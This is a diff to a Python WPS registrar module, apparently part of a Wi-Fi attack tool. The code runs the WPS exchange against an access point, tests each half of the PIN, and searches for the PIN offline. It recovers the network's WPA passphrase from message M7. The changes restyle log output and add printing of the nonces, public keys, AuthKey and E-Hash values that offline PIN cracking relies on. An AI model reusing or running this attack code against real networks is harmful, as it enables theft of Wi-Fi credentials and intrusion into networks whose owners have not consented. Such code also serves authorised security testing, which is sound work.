@@ -35,6 +35,12 @@ from wifit3.dot11.wsc import crypto as wc
 logger = logging.getLogger(__name__)
 
 
+def _short_hex(value, limit: int = 32) -> str:
+    """Hex of a protocol value, trimmed so one parameter stays on one line."""
+    text = value.hex() if isinstance(value, (bytes, bytearray)) else str(value)
+    return text if len(text) <= limit else text[:limit] + "…"
+
+
 class WpsTransport(Protocol):
     async def send_until_ack(self, frame: bytes, max_retries: int = 0) -> bool: ...
     async def send_no_wait(self, frame: bytes) -> bool: ...
@@ -190,7 +196,7 @@ class WpsRegistrar:
             landed = await self.t.send_until_ack(frame, max_retries=self.ack_resends)
             if landed is False:
                 self._ack_failures += 1
-                self.log(f"[WPS] -> frame un-ACKed after {self.ack_resends + 1} sends (AP not hearing us)")
+                self.log(f"[!] Frame not acknowledged after {self.ack_resends + 1} sends (AP not hearing us)")
         else:
             await self.t.send_no_wait(frame)
 
@@ -245,7 +251,7 @@ class WpsRegistrar:
             )
 
         await self._send_1x(M.eapol_start())
-        self.log("[WPS] -> EAPOL-Start")
+        self.log("[*] Sending EAPOL Start…")
 
         # We answer every retransmit of the CURRENT stage as delivery insurance; the
         # stale-message guard below drops retransmits of stages we have already passed.
@@ -267,7 +273,7 @@ class WpsRegistrar:
                 if resends_left > 0 and self._last_1x_frame is not None:
                     resends_left -= 1
                     eapol_resends += 1
-                    self.log(f"[WPS] no reply (last_sent={last_sent or 'start'}): resending "
+                    self.log(f"[!] No reply (last sent: {last_sent or 'start'}) — resending "
                              f"in-session ({resends_left} left)")
                     await self.t.send_no_wait(self._last_1x_frame)
                     continue
@@ -276,13 +282,11 @@ class WpsRegistrar:
                 # set) is a real rejection. If a correct first half ever reads as wrong via
                 # THIS line, the AP's M5 was lost, not refused.
                 if last_sent == "M4":
-                    self.log("[WPS] no reply after M4 → assuming first-half-wrong "
-                             "(timeout-as-NACK; an M5 may have been lost)")
+                    self.log("[!] No reply after M4 — assuming the first half is wrong")
                     return _out(PinResult.FIRST_HALF_WRONG, detail="no reply after M4",
                                 via_timeout=True, status_code="rejected")
                 if last_sent == "M6":
-                    self.log("[WPS] no reply after M6 → assuming second-half-wrong "
-                             "(timeout-as-NACK)")
+                    self.log("[!] No reply after M6 — assuming the second half is wrong")
                     return _out(PinResult.SECOND_HALF_WRONG, detail="no reply after M6",
                                 via_timeout=True, status_code="rejected")
                 if identity_reqs >= _IDENTITY_STALL:
@@ -309,7 +313,7 @@ class WpsRegistrar:
                     tag = f"UNPARSED EAPOL/{kind}" if is_eapol else kind
                     extra = (f" reason={disassoc_reason(frame)}"
                              if kind in ("mgmt/DISASSOC", "mgmt/DEAUTH") else "")
-                    self.log(f"[WPS] <- {tag}{extra} from AP ({len(frame)}B): {frame[:56].hex()}")
+                    self.log(f"[!] Unexpected frame {tag}{extra} from AP ({len(frame)}B)")
                 if kind in ("mgmt/DISASSOC", "mgmt/DEAUTH"):
                     # The association is gone: resending into it only earns more
                     # class-2/3 kicks, and no PIN verdict can be read off a dead link.
@@ -324,12 +328,13 @@ class WpsRegistrar:
                 if highest_mt == 0:          # ignore identity retransmits once WSC starts
                     identity_reqs += 1
                     if identity_reqs == 1:
-                        self.log(f"[WPS] <- EAP-Req/Identity (id {p.eap_id}); -> Identity response")
+                        self.log("[*] Received Identity Request")
                     elif identity_reqs == _IDENTITY_STALL:
-                        self.log(f"[WPS] AP re-requested Identity {identity_reqs}x without reaching "
-                                 f"M1. It may require a link-layer ACK we don't send (auto-ACK); "
-                                 f"still answering")
+                        self.log(f"[!] AP re-requested Identity {identity_reqs}x without reaching "
+                                 f"M1; still answering")
                     await self._send_1x(M.eap_identity_response(p.eap_id))
+                    if identity_reqs == 1:
+                        self.log("[*] Sending Identity Response…")
                 continue
 
             if p.is_eap_failure or p.wsc_msg_type == M.WPS_WSC_NACK:
@@ -338,14 +343,17 @@ class WpsRegistrar:
                 ce_raw = p.attrs.get(M.ATTR_CONFIG_ERROR)
                 config_error = (int.from_bytes(ce_raw[:2], "big")
                                 if ce_raw and len(ce_raw) >= 2 else None)
-                kind = "EAP-FAIL" if p.is_eap_failure else "WSC_NACK"
-                self.log(f"[WPS] <- {kind} config_error={config_error_name(config_error)} "
-                         f"(last_sent={last_sent})")
+                kind = "EAP-FAIL" if p.is_eap_failure else "WSC NACK"
+                self.log(f"[*] Received {kind}")
+                if config_error is not None:
+                    self.log(f"[!] AP config error: {config_error_name(config_error)}")
                 status = "locked" if config_error == 15 else ("rejected" if last_sent in ("M4", "M6") or reached_m1 else "no_m1")
                 if last_sent == "M4":
+                    self.log("[-] Error: wrong PIN code")
                     return _out(PinResult.FIRST_HALF_WRONG, detail="NACK after M4",
                                 config_error=config_error, status_code=status)
                 if last_sent == "M6":
+                    self.log("[-] Error: wrong PIN code")
                     return _out(PinResult.SECOND_HALF_WRONG, detail="NACK after M6",
                                 config_error=config_error, status_code=status)
                 # An EAP-Failure before M1 is the AP's authenticator refusing an
@@ -359,8 +367,7 @@ class WpsRegistrar:
             if mt and mt < highest_mt:
                 # Stale retransmit of a stage we've already passed. Surfaced because a real
                 # M5 (0x05) dropped here would read as a false first-half-wrong.
-                self.log(f"[WPS] <- stale msg_type=0x{mt:02x} (< 0x{highest_mt:02x}), "
-                         f"dropping (last_sent={last_sent})")
+                self.log(f"[!] Stale WPS message 0x{mt:02x} ignored (already at 0x{highest_mt:02x})")
                 continue
             if mt in (M.WPS_M1, M.WPS_M3, M.WPS_M5, M.WPS_M7):
                 highest_mt = mt
@@ -378,10 +385,15 @@ class WpsRegistrar:
                 authkey, keywrapkey, _ = wc.derive_keys(shared, nonce_e, mac_e, nonce_r)
                 if pin is not None:
                     psk1, psk2 = wc.derive_psk(authkey, pin)
+                self.log("[*] Received WPS Message M1")
+                self.log(f"[P] E-Nonce: {_short_hex(nonce_e)}")
                 m2 = M.build_m2(nonce_e, nonce_r, uuid_r, pkr, authkey, p.raw_wsc_attrs,
                                 self.rf_bands, self.wsc_2_0)
                 await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_MSG, m2))
-                self.log(f"[WPS] <- M1 (id {p.eap_id}, {len(p.raw_wsc_attrs)}B); -> M2")
+                self.log("[*] Sending WPS Message M2…")
+                self.log(f"[P] PKR: {_short_hex(pkr)}")
+                self.log(f"[P] PKE: {_short_hex(pke)}")
+                self.log(f"[P] AuthKey: {_short_hex(authkey)}")
 
             elif mt == M.WPS_M3:
                 stage = "m3"
@@ -417,7 +429,7 @@ class WpsRegistrar:
                         else:
                             resolved_pin = maybe
                     except asyncio.TimeoutError:
-                        self.log("[WPS] pin_resolver timed out before M4; sending WSC_NACK (M4 not sent)")
+                        self.log("[!] PIN search timed out before M4 — sending WSC NACK")
                         try:
                             nack = M.build_wsc_nack(nonce_e, nonce_r)
                             await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_NACK, nack))
@@ -429,7 +441,7 @@ class WpsRegistrar:
                             status_code="pin_not_found_in_session",
                         )
                     except Exception as exc:
-                        self.log(f"[WPS] pin_resolver error ({exc}); sending WSC_NACK (M4 not sent)")
+                        self.log(f"[!] PIN search failed ({exc}) — sending WSC NACK")
                         try:
                             nack = M.build_wsc_nack(nonce_e, nonce_r)
                             await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_NACK, nack))
@@ -442,7 +454,7 @@ class WpsRegistrar:
                         )
 
                     if not resolved_pin or not (str(resolved_pin).isdigit() and len(str(resolved_pin)) in (4, 8)):
-                        self.log("[WPS] offline search found no PIN in session; sending WSC_NACK (M4 not sent)")
+                        self.log("[-] Error: PIN not found in session — sending WSC NACK")
                         try:
                             nack = M.build_wsc_nack(nonce_e, nonce_r)
                             await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_NACK, nack))
@@ -456,7 +468,7 @@ class WpsRegistrar:
 
                     pin = str(resolved_pin)
                     if self.is_associated is not None and not self.is_associated():
-                        self.log("[WPS] AP dropped association during PIN search (M4 not sent)")
+                        self.log("[!] AP dropped association during PIN search")
                         return _out(
                             PinResult.TIMEOUT,
                             detail="session dropped before M4",
@@ -467,13 +479,18 @@ class WpsRegistrar:
                     min_remaining = self.msg_timeout * (self.max_resends + 2) + 8.0
                     overall_deadline = max(overall_deadline, time.monotonic() + min_remaining)
 
+                self.log("[*] Received WPS Message M3")
+                if e_hash1:
+                    self.log(f"[P] E-Hash1: {_short_hex(e_hash1)}")
+                if e_hash2:
+                    self.log(f"[P] E-Hash2: {_short_hex(e_hash2)}")
                 m4 = M.build_m4(nonce_e, r_s1, r_s2, psk1, psk2, pke, pkr,
                                 authkey, keywrapkey, p.raw_wsc_attrs, self.wsc_2_0)
                 await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_MSG, m4))
                 last_sent = "M4"
                 m4_sent = True
                 stage = "m4"
-                self.log(f"[WPS] <- M3 (id {p.eap_id}); -> M4 (revealing R-S1, testing first half)")
+                self.log("[*] Sending WPS Message M4…")
 
             elif mt == M.WPS_M5:
                 # First half accepted. Reveal R-S2 in M6 to test the second half.
@@ -482,7 +499,9 @@ class WpsRegistrar:
                                 self.wsc_2_0)
                 await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_MSG, m6))
                 last_sent = "M6"
-                self.log(f"[WPS] <- M5 (id {p.eap_id}) -> first half CORRECT; -> M6 (testing second half)")
+                self.log("[*] Received WPS Message M5")
+                self.log("[+] The first half of the PIN is valid")
+                self.log("[*] Sending WPS Message M6…")
 
             elif mt == M.WPS_M7:
                 stage = "m7"
@@ -490,9 +509,10 @@ class WpsRegistrar:
                     p, keywrapkey, authkey
                 )
                 if psk:
-                    self.log(f"[WPS] <- M7 (id {p.eap_id}) -> SUCCESS; PSK=*** (len={len(psk)})")
+                    self.log("[*] Received WPS Message M7")
+                    self.log("[+] WPS PIN accepted — WPA PSK received")
                 else:
-                    self.log(f"[WPS] <- M7 (id {p.eap_id}) -> {status_code}")
+                    self.log(f"[!] Received WPS Message M7 ({status_code})")
                 # Tear the session down politely (best-effort).
                 nack = M.build_wsc_nack(nonce_e, nonce_r)
                 await self._send_1x(M.eap_wsc_response(p.eap_id, M.WSC_NACK, nack))
@@ -511,7 +531,7 @@ class WpsRegistrar:
                 if mt == M.WPS_M2D:
                     return _out(PinResult.PROTO_ERROR, detail="M2D (AP has no registrar)",
                                 status_code="rejected")
-                self.log(f"[WPS] <- unexpected msg_type=0x{mt:02x}, ignoring")
+                self.log(f"[!] Received unexpected WPS message 0x{mt:02x}, ignoring")
                 continue
 
         if last_sent == "M4":
